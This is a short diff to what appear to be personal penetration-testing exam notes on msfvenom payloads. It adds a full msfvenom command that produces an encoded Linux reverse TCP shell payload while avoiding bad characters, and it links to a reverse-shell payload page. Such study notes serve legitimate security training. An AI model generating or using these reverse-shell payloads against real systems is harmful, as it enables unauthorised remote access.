@@ -3,6 +3,10 @@
 * Allowed in exam
 * **Web full shell**: https://github.com/lethanhtung01011980/Notes/wiki/Create-reverse-shell-payload
 
+To avoid bad characters
+* `-b "\x00\x0a\x0d\x20"`
+* `msfvenom -p linux/x86/shell_reverse_tcp LPORT=4444 -f python -b "\x00\x0a\x0d\x20" -e x86/shikata_ga_nai`
+
 ## 1. Staged vs. non-staged payloads
 * Default in MSF is staged payload.
 * List payload: `msfvenom -l payload`
